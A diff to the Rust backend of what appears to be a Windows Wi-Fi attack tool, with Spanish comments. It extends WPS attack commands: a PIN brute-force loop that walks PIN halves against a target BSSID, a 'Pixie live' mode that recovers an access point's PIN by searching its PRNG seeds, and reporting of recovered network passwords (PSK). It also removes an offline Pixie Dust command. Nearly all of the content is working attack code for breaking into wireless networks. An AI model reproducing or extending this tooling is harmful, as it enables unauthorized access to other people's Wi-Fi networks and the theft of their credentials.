@@ -1734,6 +1734,8 @@ pub async fn aic_wps_scan(
 #[derive(Debug, Default, PartialEq)]
 pub(crate) struct WpsProbeSummary {
     pub associated: bool,
+    /// Código de estado del AssocResp (`assoc=Some(N)`); None si no se asoció.
+    pub assoc_status: Option<u16>,
     pub identity: bool,
     pub m1: bool,
     pub m2: bool,
@@ -1756,6 +1758,16 @@ pub(crate) struct WpsProbeSummary {
     pub pin_ok: Option<String>,
 }
 
+/// Motivo real de una asociación 802.11 no completada (sin mensajes obsoletos
+/// de bloqueos ya superados). `None` = el AP no devolvió AssocResp.
+fn assoc_failure_text(status: Option<u16>) -> String {
+    match status {
+        Some(17) => "el AP rechazó la asociación (AssocResp status 17: AP unable to handle additional associated stations)".to_string(),
+        Some(c) => format!("el AP rechazó la asociación (AssocResp status {c})"),
+        None => "el AP no devolvió AssocResp".to_string(),
+    }
+}
+
 /// Interpreta la línea `AIC_WPS_PROBE_RESULT` del worker. Devuelve None si no
 /// llegó (el script no produjo salida o UAC cancelado). No inventa: cada
 /// booleano sale del token real de esa línea.
@@ -1764,8 +1776,13 @@ pub(crate) fn parse_wps_probe_result(out: &str) -> Option<WpsProbeSummary> {
     let toks: Vec<&str> = line.split_whitespace().collect();
     let get = |k: &str| toks.iter().find_map(|t| t.strip_prefix(k));
     let flag = |k: &str| get(k).map(|v| v == "true").unwrap_or(false);
+    let assoc_status = get("assoc=")
+        .and_then(|v| v.strip_prefix("Some("))
+        .and_then(|v| v.strip_suffix(')'))
+        .and_then(|v| v.parse::<u16>().ok());
     Some(WpsProbeSummary {
-        associated: get("assoc=") == Some("Some(0)"),
+        associated: assoc_status == Some(0),
+        assoc_status,
         identity: flag("identity="),
         m1: flag("m1="),
         m2: flag("m2="),
@@ -1983,10 +2000,12 @@ pub async fn aic_wps_probe(
     let log = "C:\\Users\\Public\\aic_deauth_app.log";
     let result_file = "C:\\Users\\Public\\aic_deauth_app.result";
 
+    let response_timeout_ms = crate::app_config::num("wps.responseTimeoutMs", 6000).clamp(500, 120_000);
     let q = |s: &str| s.replace('\'', "''");
     let inner = format!(
-        "& '{}' -Mode wpsprobe -Bssid '{}' -Freq {} -SsidHex '{}' -Pin '{}' \
+        "$env:AIC_WPS_RESPONSE_TIMEOUT_MS = {}; & '{}' -Mode wpsprobe -Bssid '{}' -Freq {} -SsidHex '{}' -Pin '{}' \
          -Exe '{}' -UsbInf '{}' -LogPath '{}' -ResultPath '{}'",
+        response_timeout_ms,
         q(&script), q(&bssid), freq, q(&ssid_hex), q(&pin_digits),
         q(&exe), q(&usb_inf), q(log), q(result_file),
     );
@@ -2041,16 +2060,18 @@ pub async fn aic_wps_probe(
         let c = credential.as_ref().unwrap();
         format!("✅ PSK recuperada (M8): SSID '{}' PSK '{}'.", c.ssid, c.psk)
     } else if !sum.associated {
-        "⚠️ Asociación 802.11 NO completada. Sin enlace no hay EAPOL ni bucle PIN. Bloqueo medido: AIC monitor TX sin ACK de hardware (el AP ignora AssocReq) y AIC SM_CONNECT aborta pre-auth (IND status=1 / sin IND); Reaver.exe en Windows no es alternativa porque Npcap #85 bloquea la inyección TX. Vía a probar en campo: rt3070_wps (USB crudo RT3070, radio sana, sin FIRMWARE(8)) o WSL2+reaver con USB passthrough real. No se simula.".to_string()
+        format!("⚠️ Asociación 802.11 NO completada: {}. Sin enlace no hay EAPOL ni bucle PIN; no se simula.", assoc_failure_text(sum.assoc_status))
     } else if setup_locked {
         "❌ El AP tiene WPS bloqueado (ConfigError=15 SETUP_LOCKED); no seguir insistiendo sin desbloqueo.".into()
     } else if sum.eap_fail {
         "❌ El AP terminó el EAP con failure (WPS rechazado o intento bloqueado).".into()
     } else if !sum.m2 {
         if combined.contains("AIC_WPS_PROBE m2d") || combined.contains("M2D") {
-            "⚠️ El AP respondió M2D (registrador WPS NO activo / sin sesión PIN-PBC abierta). No es fallo del PIN ni del código. Activa WPS en el router (botón WPS o «WPS PIN» en su UI) y vuelve a intentar dentro de la ventana (~2 min).".into()
+            "⚠️ El AP respondió M2D (registrador WPS sin sesión activa ahora; no concede PIN). El WSC_ACK se envió automáticamente y la sonda se detuvo sin reintentar; sin M2 no hay M4/M6. No es fallo del PIN ni del código.".into()
+        } else if combined.contains("sin_respuesta_eap") {
+            "⚠️ Asociado, pero el AP no respondió al inicio WPS dentro de la ventana de respuesta (sin EAP-Request/Identity/WSC_Start/M2/M2D → no hubo M1→M2). No es fallo del PIN ni del código.".into()
         } else {
-            "⚠️ Asociado, pero el AP no envió M2 (no respondió al M1 WPS). Puede estar fuera de ventana WPS o filtrar el enrollee.".into()
+            "⚠️ Asociado, pero el AP no respondió al inicio WPS (sin EAP-Request/Identity → no hubo M1→M2). No es fallo del PIN ni del código.".into()
         }
     } else if !sum.m3 {
         "⚠️ M2 recibido, pero no se pudo completar M3 (cripto/atributos). No se envía PIN a ciegas.".into()
@@ -2085,10 +2106,10 @@ pub async fn aic_wps_probe(
     }
 }
 
-/// E0-46 F6: AIC registrador (Pixie live) known-PIN. El worker corre M1-M7
-/// como registrador y extrae PKE/PKR/E-Hash1/2/AuthKey/E-S1/E-S2; el PIN
-/// conocido se usa para R-Hash1/2 en M4/M6. éxito SOLO con pixie_pin real
-/// (no simulado). M2D/sin M3-M7 o sin pixie se reporta honesto.
+/// E0-46 F6: AIC registrador (Pixie live). Con PIN de 8 dígitos se usan R-Hash1/2
+/// conocidos; con PIN vacío/`pixie` se busca la semilla del PRNG del AP tras M3
+/// (`pixie_recover_pin_from_seeds`) y se recupera el PIN real. Éxito SOLO con
+/// pixie_pin real (no simulado). M2D/sin M3-M7 o sin pixie se reporta honesto.
 #[command]
 pub async fn aic_wps_registrar_probe(
     bssid: String,
@@ -2109,10 +2130,16 @@ pub async fn aic_wps_registrar_probe(
     let ssid = ssid.trim().to_string();
     if ssid.is_empty() || ssid.len() > 32 { return fail("❌ SSID vacío o > 32 bytes".into()); }
     let pin_trim = pin.trim().to_string();
-    let pin_digits: String = pin_trim.chars().filter(|c| c.is_ascii_digit()).collect();
-    if pin_digits.len() != 8 {
-        return fail("El modo registrador/Pixie live necesita un PIN de 8 digitos (con 7 se calcula el checksum en el worker)".into());
-    }
+    let pixie_mode = pin_trim.is_empty() || pin_trim.eq_ignore_ascii_case("pixie");
+    let pin_arg = if pixie_mode {
+        "pixie".to_string()
+    } else {
+        let pin_digits: String = pin_trim.chars().filter(|c| c.is_ascii_digit()).collect();
+        if pin_digits.len() != 8 {
+            return fail("El modo registrador necesita un PIN de 8 digitos, o vacío/«pixie» para recuperarlo por semilla PRNG".into());
+        }
+        pin_digits
+    };
     let root = match usb_tx_root() {
         Some(d) => d,
         None => return fail("❌ Binarios usb_tx no encontrados (aic_fw.exe). Compila driver_re/usb_tx.".into()),
@@ -2142,14 +2169,35 @@ pub async fn aic_wps_registrar_probe(
     let result_file = "C:\\Users\\Public\\aic_deauth_app.result";
 
     let q = |s: &str| s.replace('\'', "''");
+    // Detener comparte el fichero de cancelación del bucle WPS: la fase Pixie
+    // también se puede abortar desde la UI mientras corre la búsqueda.
+    let (progress_file, cancel_file) = wps_temp_paths();
+    let progress_s = progress_file.to_string_lossy().into_owned();
+    let cancel_s = cancel_file.to_string_lossy().into_owned();
+    // Pixie por semilla: ventana de semillas alrededor de ahora (el AP siembra
+    // su PRNG al arrancar). Límites en config/uifipill.json (`wps.pixie*`).
+    let pixie_seeds = crate::app_config::num("wps.pixieSeedCount", 3600).min(200_000);
+    let pixie_window = crate::app_config::num("wps.pixieSeedWindowSecs", 3600).min(86_400);
+    let pixie_model = crate::app_config::text("wps.pixiePrng", "sha256");
+    let seed_start = std::time::SystemTime::now()
+        .duration_since(std::time::UNIX_EPOCH)
+        .map(|d| d.as_secs())
+        .unwrap_or(0)
+        .saturating_sub(pixie_window);
     let inner = format!(
-        "& '{}' -Mode wpsreg -Bssid '{}' -Freq {} -SsidHex '{}' -Pin '{}' \
+        "$env:AIC_WPS_PIXIE_SEEDS = {}; $env:AIC_WPS_PIXIE_MODEL = '{}'; $env:AIC_WPS_PIXIE_SEED_START = {}; \
+         & '{}' -Mode wpsreg -Bssid '{}' -Freq {} -SsidHex '{}' -Pin '{}' \
+         -ProgressPath '{}' -CancelPath '{}' \
          -Exe '{}' -UsbInf '{}' -LogPath '{}' -ResultPath '{}'",
-        q(&script), q(&bssid), freq, q(&ssid_hex), q(&pin_digits),
+        pixie_seeds, q(&pixie_model), seed_start,
+        q(&script), q(&bssid), freq, q(&ssid_hex), q(&pin_arg),
+        q(&progress_s), q(&cancel_s),
         q(&exe), q(&usb_inf), q(log), q(result_file),
     );
 
     let _guard = aic_lock().lock().await;
+    let _ = std::fs::remove_file(&cancel_file);
+    let _ = std::fs::remove_file(&progress_file);
     let _ = std::fs::remove_file(result_file);
     let _ = std::fs::remove_file(format!("{result_file}.out"));
     let _ = std::fs::remove_file(format!("{result_file}.code"));
@@ -2192,8 +2240,13 @@ pub async fn aic_wps_registrar_probe(
     }
     let success = sum.pixie_pin != "none";
     let reason = sum.inconclusive.clone().unwrap_or_else(|| sum.pixie_none.clone());
+    let seed_hit = combined.contains("pixie_seed=");
     let message = if success {
-        format!("✅ Pixie live: PIN {}", sum.pixie_pin)
+        if seed_hit {
+            format!("✅ Pixie por semilla PRNG: PIN {} (recuperado en el intercambio)", sum.pixie_pin)
+        } else {
+            format!("✅ Pixie live: PIN {}", sum.pixie_pin)
+        }
     } else if sum.cancelled {
         "⚠️ Pixie live cancelado por el usuario.".to_string()
     } else if sum.m1 && !sum.m2 {
@@ -2202,7 +2255,7 @@ pub async fn aic_wps_registrar_probe(
         format!("⚠️ Pixie live: sin M1/M3-M7 del objetivo; el modo registrador espera un enrollee WPS ({})",
             if reason.is_empty() { "sin M7/M3-M7".to_string() } else { reason })
     } else {
-        format!("⚠️ Pixie live: sin PSK ({})", if reason.is_empty() { "sin M7/M3-M7".to_string() } else { reason })
+        format!("⚠️ Pixie live: sin PIN/PSK ({})", if reason.is_empty() { "sin M7/M3-M7".to_string() } else { reason })
     };
     AicWpsProbeResult {
         success,
@@ -2281,9 +2334,9 @@ pub(crate) fn parse_wps_progress_line(line: &str) -> Option<WpsProgressLine> {
 
 pub(crate) fn wps_progress_message(p: &WpsProgressLine) -> String {
     let inconclusive = if p.retry > 0 {
-        format!("inconcluso (timeout/transporte): reintento {} del mismo PIN; no se marca como incorrecto", p.retry)
+        format!("inconcluso (timeout/transporte tras respuesta del AP): reintento {} del mismo PIN; no se marca como incorrecto", p.retry)
     } else {
-        "inconcluso (timeout/transporte): no se marca el PIN como incorrecto; se reintenta el mismo PIN".to_string()
+        "inconcluso (M2D, sin respuesta EAP o timeout): no se marca el PIN como incorrecto; el bucle decide si reintenta o se detiene".to_string()
     };
     let base = match p.outcome.as_str() {
         "primera_mitad_rechazada" => "primera mitad rechazada en M4; pasa a la siguiente P1",
@@ -2345,62 +2398,6 @@ fn wps_stop_reason(out: &str) -> Option<String> {
 /// asociado; cada intento es M1–M8 real. Éxito SOLO con PSK real de M8; parada
 /// ante ConfigError=15 (lockout), cancelación, tope o fallo de transporte (sin
 /// marcar el PIN como incorrecto). Límites en `config/uifipill.json` (`wps`).
-#[derive(serde::Serialize)]
-pub struct AicWpsPixieResult {
-    pub success: bool,
-    pub pin: Option<String>,
-    pub message: String,
-    pub output: String,
-}
-
-/// Pixie offline: recibe los 7 valores hex (PKE PKR E-Hash1 E-Hash2 AuthKey
-/// E-S1 E-S2) y ejecuta el worker `pixie` (pixiewps-equivalent) sin AIC/Npcap.
-#[command]
-pub fn aic_wps_pixie(inputs: String) -> AicWpsPixieResult {
-    let fail = |msg: String| AicWpsPixieResult {
-        success: false,
-        pin: None,
-        message: msg,
-        output: String::new(),
-    };
-    let parts: Vec<&str> = inputs
-        .split(|c: char| c == '|' || c.is_whitespace())
-        .filter(|s| !s.is_empty())
-        .collect();
-    if parts.len() != 7 {
-        return fail("❌ Pixie necesita 7 valores hex: PKE PKR E-Hash1 E-Hash2 AuthKey E-S1 E-S2 (separados por espacio o |).".into());
-    }
-    let exe = match usb_tx_exe("aic_fw.exe") {
-        Ok(e) => e,
-        Err(e) => return fail(e),
-    };
-    let output = match std::process::Command::new(&exe)
-        .arg("pixie")
-        .args(parts)
-        .output()
-    {
-        Ok(o) => o,
-        Err(e) => return fail(format!("❌ No se pudo ejecutar aic_fw.exe: {e}")),
-    };
-    let text = String::from_utf8_lossy(&output.stdout).to_string();
-    let pin = text
-        .lines()
-        .find_map(|l| l.strip_prefix("PIXIE_PIN="))
-        .map(|s| s.trim().to_string())
-        .filter(|s| !s.is_empty());
-    let message = if let Some(pin) = &pin {
-        format!("✅ Pixie: PIN={pin} (offline desde captura/AuthKey).")
-    } else {
-        "❌ Pixie: sin coincidencia (AP no vulnerable, inputs incompletos o AuthKey ausente).".to_string()
-    };
-    AicWpsPixieResult {
-        success: pin.is_some(),
-        pin,
-        message,
-        output: text,
-    }
-}
-
 #[command]
 pub async fn aic_wps_pin_loop(
     app: tauri::AppHandle,
@@ -2442,6 +2439,7 @@ pub async fn aic_wps_pin_loop(
     }
     let pin_delay_ms = crate::app_config::num("wps.pinDelayMs", 200).min(60_000);
     let step_timeout_ms = crate::app_config::num("wps.stepTimeoutMs", 15_000).clamp(1_000, 120_000);
+    let response_timeout_ms = crate::app_config::num("wps.responseTimeoutMs", 6000).clamp(500, 120_000);
     let max_attempts = max_attempts_cfg;
     let inconclusive_retries = crate::app_config::num("wps.inconclusiveRetries", 3).clamp(0, 20);
 
@@ -2479,7 +2477,7 @@ pub async fn aic_wps_pin_loop(
     let q = |s: &str| s.replace('\'', "''");
     let pin_arg = format!("auto:{p1}:{p2}");
     let inner = format!(
-        "$env:AIC_WPS_INCONCLUSIVE_RETRIES = {inconclusive_retries}; & '{}' -Mode wpsprobe -Bssid '{}' -Freq {} -SsidHex '{}' -Pin '{}' \
+        "$env:AIC_WPS_INCONCLUSIVE_RETRIES = {inconclusive_retries}; $env:AIC_WPS_RESPONSE_TIMEOUT_MS = {response_timeout_ms}; & '{}' -Mode wpsprobe -Bssid '{}' -Freq {} -SsidHex '{}' -Pin '{}' \
          -WpsMaxAttempts {} -WpsDelayMs {} -WpsStepTimeoutMs {} \
          -ProgressPath '{}' -CancelPath '{}' \
          -Exe '{}' -UsbInf '{}' -LogPath '{}' -ResultPath '{}'",
@@ -2588,21 +2586,23 @@ pub async fn aic_wps_pin_loop(
     } else if status == "exhausted" {
         format!("⚠️ Espacio PIN agotado (P1 0000–9999 / P2 000–999) sin PSK real tras {} intento(s).", attempts)
     } else if !sum.associated || status == "unassociated" {
-        "⚠️ Asociación 802.11 NO completada: sin enlace no hay EAPOL ni bucle PIN. Bloqueo medido: AIC monitor TX sin ACK de hardware (el AP ignora AssocReq) y AIC SM_CONNECT aborta pre-auth (IND status=1 / sin IND); Reaver.exe en Windows no es alternativa porque Npcap #85 bloquea la inyección TX. Vía a probar en campo: rt3070_wps (USB crudo RT3070, radio sana, sin FIRMWARE(8)) o WSL2+reaver con USB passthrough real. No se simula.".to_string()
+        format!("⚠️ Asociación 802.11 NO completada: {}. Sin enlace no hay EAPOL ni bucle PIN; no se simula.", assoc_failure_text(sum.assoc_status))
     } else if let Some(reason) = stop_reason {
         let reason_low = reason.to_lowercase();
         let m2d_seen = combined.contains("AIC_WPS_PROBE m2d");
         if reason_low.contains("m2d") {
-            format!("⚠️ El AP respondió M2D ({}). El registrador WPS NO está en sesión activa: el router no concede enrolamiento PIN ahora. No es un fallo del PIN ni del código. Activa WPS en el router (botón WPS o «WPS PIN» en su UI) y vuelve a intentar dentro de la ventana (~2 min).", reason)
+            format!("⚠️ El AP respondió M2D ({}): registrador WPS sin sesión activa ahora; no concede PIN. El WSC_ACK se envió automáticamente y el intento se detuvo sin reintentar; sin M2 no hay M4/M6. No es fallo del PIN ni del código.", reason)
+        } else if reason_low.contains("sin_respuesta_eap") || reason_low.contains("sin respuesta eap") {
+            format!("⚠️ El AP no respondió al inicio WPS dentro de la ventana de respuesta (sin EAP-Request/Identity/WSC_Start/M2/M2D → no hubo M1→M2) ({}). Asociación 802.11 correcta; no es fallo del PIN ni del código.", reason)
         } else if reason_low.contains("sin m1") || reason_low.contains("identity") {
             let extra = if m2d_seen {
                 " El primer intento sí recibió M2D del AP; después dejó de responder al inicio WPS."
             } else {
                 ""
             };
-            format!("⚠️ El AP no respondió al inicio WPS (sin EAP-Request/Identity, así que no se llegó a enviar M1) ({}). Suele indicar WPS desactivado, fuera de la ventana de enrolamiento o que el AP ignora la sesión; no es un fallo del PIN ni del código.{} Comprueba que WPS esté activo (botón o «WPS PIN» en su UI) y reintenta dentro de la ventana (~2 min).", reason, extra)
+            format!("⚠️ El AP no respondió al inicio WPS (sin EAP-Request/Identity, así que no hubo M1→M2) ({}). Asociación 802.11 correcta; no es fallo del PIN ni del código.{}", reason, extra)
         } else if m2d_seen && !reason_low.contains("asociacion") {
-            format!("⚠️ El AP respondió M2D durante el intento ({}). El registrador WPS NO está en sesión activa: el router no concede enrolamiento PIN ahora. No es un fallo del PIN ni del código. Activa WPS en el router (botón WPS o «WPS PIN» en su UI) y vuelve a intentar dentro de la ventana (~2 min).", reason)
+            format!("⚠️ El AP respondió M2D durante el intento ({}): registrador WPS sin sesión activa ahora; no concede PIN. El WSC_ACK se envió automáticamente; sin M2 no hay M4/M6. No es fallo del PIN ni del código.", reason)
         } else {
             format!("⚠️ Bucle detenido sin PSK ({}). No se marca el PIN como incorrecto ni se simula éxito.", reason)
         }
@@ -3164,6 +3164,7 @@ mod tests {
         let ok = "AIC_WPS_PROBE_RESULT assoc=Some(0) identity=true m1=true m2=true pubr_len=192 m3=true m4=true cfg_error=Some(0) eap_fail=false data_ap=3";
         let s = parse_wps_probe_result(ok).expect("resultado");
         assert!(s.associated);
+        assert_eq!(s.assoc_status, Some(0));
         assert!(s.m1 && s.m2 && s.m3 && s.m4);
         assert_eq!(s.cfg_error, Some(0));
         assert!(!s.eap_fail && !s.arg_error);
@@ -3172,8 +3173,17 @@ mod tests {
         let noassoc = "AIC_WPS_PROBE_RESULT assoc=None identity=false m1=true m2=false pubr_len=0 m3=false m4=false cfg_error=None eap_fail=false data_ap=0";
         let s = parse_wps_probe_result(noassoc).expect("resultado");
         assert!(!s.associated);
+        assert_eq!(s.assoc_status, None);
         assert!(!s.m2 && !s.m4);
         assert_eq!(s.cfg_error, None);
+
+        // Rechazo real del AP: status 17 se conserva y se explica sin D-04.
+        let rej = "AIC_WPS_PROBE_RESULT assoc=Some(17) identity=false m1=false m2=false cfg_error=None";
+        let s = parse_wps_probe_result(rej).expect("resultado");
+        assert!(!s.associated);
+        assert_eq!(s.assoc_status, Some(17));
+        assert!(assoc_failure_text(s.assoc_status).contains("status 17"));
+        assert!(assoc_failure_text(None).contains("no devolvió AssocResp"));
 
         // PIN rechazado en M4 con ConfigError.
         let bad = "AIC_WPS_PROBE_RESULT assoc=Some(0) identity=true m1=true m2=true pubr_len=192 m3=true m4=true cfg_error=Some(18) eap_fail=false data_ap=3";
@@ -3250,8 +3260,9 @@ mod tests {
         assert_eq!(first.retry, 0);
         let m = wps_progress_message(&first);
         assert!(m.contains("no se marca el PIN como incorrecto"), "{m}");
-        assert!(m.contains("se reintenta el mismo PIN"), "{m}");
-        assert!(!m.contains("bucle detenido"), "{m}");
+        assert!(m.contains("M2D, sin respuesta EAP o timeout"), "{m}");
+        assert!(m.contains("decide si reintenta o se detiene"), "{m}");
+        assert!(!m.contains("se reintenta el mismo PIN"), "{m}");
 
         let retry = parse_wps_progress_line("attempt=1 max=100 pin=******** outcome=inconcluso m4=false m6=false retry=2")
             .expect("linea");
